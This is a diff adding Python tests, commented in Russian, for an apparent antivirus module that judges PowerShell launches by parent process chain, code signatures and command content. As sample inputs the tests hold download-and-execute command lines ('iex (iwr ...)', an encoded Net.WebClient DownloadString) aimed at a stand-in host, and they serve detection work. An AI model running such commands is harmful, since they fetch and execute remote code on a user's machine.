@@ -77,6 +77,96 @@ def test_parent_rules():
     assert "макрос" in r[31][0][1]
 
 
+PS = os.path.join(SYS32, r"WindowsPowerShell\v1.0\powershell.exe")
+SIGNED = {**UNSIGNED, "status": "valid", "code": 0, "signer": "Anthropic, PBC"}
+MS = {**SIGNED, "ms": True, "signer": "Microsoft Windows"}
+WEAK_CMD = f'"{PS}" -NoProfile -ExecutionPolicy Bypass -Command "iex $script"'      # так запускает Claude Code
+
+
+def _judge(command, chain, child_created=50):
+    """Вердикт powershell с цепочкой родителей [(имя, путь, подпись, создан)], ближайший первым."""
+    P = PR.Proc
+    ancestors = [P(100 + i, 101 + i, name, path, "", "", created) for i, (name, path, _, created) in enumerate(chain)]
+    trusts = {PS.lower(): MS, **{path.lower(): t for _, path, t, _ in chain}}
+    look = lambda path: (None, trusts.get(path.lower()))
+    p = P(99, 100, "powershell.exe", PS, command, "", child_created)
+    return PR.judge(p, ancestors[0] if ancestors else None, None, look, chain=ancestors)[0]
+
+
+def test_weak_command_signs_from_signed_program_ignored():
+    claude = ("claude.exe", r"C:\Users\u\AppData\Local\Programs\claude\claude.exe", SIGNED, 10)
+    cmd = ("cmd.exe", os.path.join(SYS32, "cmd.exe"), MS, 20)
+    assert _judge(WEAK_CMD, [claude]) is None
+    assert _judge(WEAK_CMD, [cmd, claude]) is None                   # через cmd — доверие от того, кто запустил cmd
+    explorer = ("explorer.exe", os.path.join(cmdline.WINDIR, "explorer.exe"), MS, 10)
+    assert _judge(WEAK_CMD, [explorer]) is not None                  # ярлык или двойной щелчок — не доверие
+    assert _judge(WEAK_CMD, [("svchost.exe", os.path.join(SYS32, "svchost.exe"), MS, 10)]) is not None   # задача
+    assert _judge(WEAK_CMD, [("tool.exe", r"C:\Users\u\Downloads\tool.exe", UNSIGNED, 10)]) is not None
+    assert _judge(WEAK_CMD, [claude], child_created=5) is not None   # PID родителя занят позже — родитель чужой
+
+
+def test_wow64_module_paths_are_real():
+    """32-битный процесс загрузил DLL по пути system32 (так NVIDIA внедряет nvspcap.dll): файл берётся из SysWOW64,
+    а загрузчик записывает system32 — модуль казался удалённым. Путь модуля должен указывать на реальный файл."""
+    wow = os.path.join(cmdline.WINDIR, "SysWOW64")
+    ps32 = os.path.join(wow, r"WindowsPowerShell\v1.0\powershell.exe")
+    dll = "msvbvm60.dll"                    # среда VB6 — только 32-битная, в system32 её нет
+    if not os.path.exists(os.path.join(wow, dll)) or os.path.exists(os.path.join(SYS32, dll)) or not os.path.exists(ps32):
+        pytest.skip(f"нужен {dll} только в SysWOW64 и 32-битный PowerShell")
+    script = ("$k = Add-Type -MemberDefinition '[DllImport(\"kernel32.dll\", CharSet=CharSet.Unicode)] public static "
+              "extern IntPtr LoadLibraryW(string p);' -Name K -Namespace W -PassThru; "
+              f"if ($k::LoadLibraryW('{os.path.join(SYS32, dll)}') -ne 0) {{ 'ok' }}; [Console]::Out.Flush(); "
+              "Start-Sleep 30")
+    proc = subprocess.Popen([ps32, "-NoProfile", "-Command", script], stdout=subprocess.PIPE, text=True,
+                            creationflags=0x08000000)
+    try:
+        assert proc.stdout.readline().strip() == "ok"
+        with memory.Process(proc.pid) as mp:
+            path = next(m[2] for m in mp.modules() if os.path.basename(m[2]).lower() == dll)
+        assert os.path.exists(path) and "\\syswow64\\" in path.lower(), path
+    finally:
+        proc.kill()
+
+
+def test_signature_checked_for_file_over_size_limit(tmp_path):
+    """Файл больше лимита не сканируется, но подпись проверяется: по ней доверие запустившей программе
+    (claude.exe — 360 МБ, больше лимита проверки)."""
+    from avcore import files
+    db = Database(tmp_path / "av.db")
+    try:
+        scanner = files.FileScanner(db, YaraEngine([BUNDLED_RULES], tmp_path / "c"), quick_filter=False, max_size=1024,
+                                    use_cache=False, dedup_links=False)
+        out, t = files.inspect_file(scanner, os.path.join(SYS32, "notepad.exe"))
+    finally:
+        db.close()
+    assert out.analysis is None and out.skipped and "больше лимита" in out.skipped.reason
+    assert t and t["status"] == "valid" and t["ms"]
+
+
+def _enc(script: str) -> str:
+    import base64
+    return f'"{PS}" -NoProfile -EncodedCommand ' + base64.b64encode(script.encode("utf-16-le")).decode()
+
+
+def test_strong_command_signs_always_found():
+    claude = ("claude.exe", r"C:\Users\u\AppData\Local\Programs\claude\claude.exe", SIGNED, 10)
+    commands = [f'"{PS}" -ep bypass -c "iex (iwr https://example.test/a.ps1)"',
+                _enc("IEX (New-Object Net.WebClient).DownloadString('https://example.test/a')"),   # загрузка внутри
+                f'"{PS}" -EncodedCommand QUJDREVGR0hJSktMTU5PUA==']     # не раскодировать в текст — содержимое скрыто
+    for command in commands:
+        f = _judge(command, [claude])
+        assert f is not None and f.severity >= Severity.LOW, command
+
+
+def test_decoded_command_judged_by_content():
+    """Раскодированная -EncodedCommand оценивается по содержимому: так передают скрипты Claude Code и VS Code."""
+    claude = ("claude.exe", r"C:\Users\u\AppData\Local\Programs\claude\claude.exe", SIGNED, 10)
+    explorer = ("explorer.exe", os.path.join(cmdline.WINDIR, "explorer.exe"), MS, 10)
+    harmless = _enc("$ErrorActionPreference='SilentlyContinue'; [Console]::In.ReadToEnd() | Out-Null")
+    assert _judge(harmless, [claude]) is None
+    assert _judge(harmless, [explorer]) is not None                  # из ярлыка — по-прежнему подозрительно
+
+
 @pytest.mark.parametrize("path", [os.path.join(cmdline.WINDIR, "SysWOW64", "kernel32.dll"),
                                   os.path.join(SYS32, "notepad.exe")])
 def test_image_diff_applies_relocations(path):
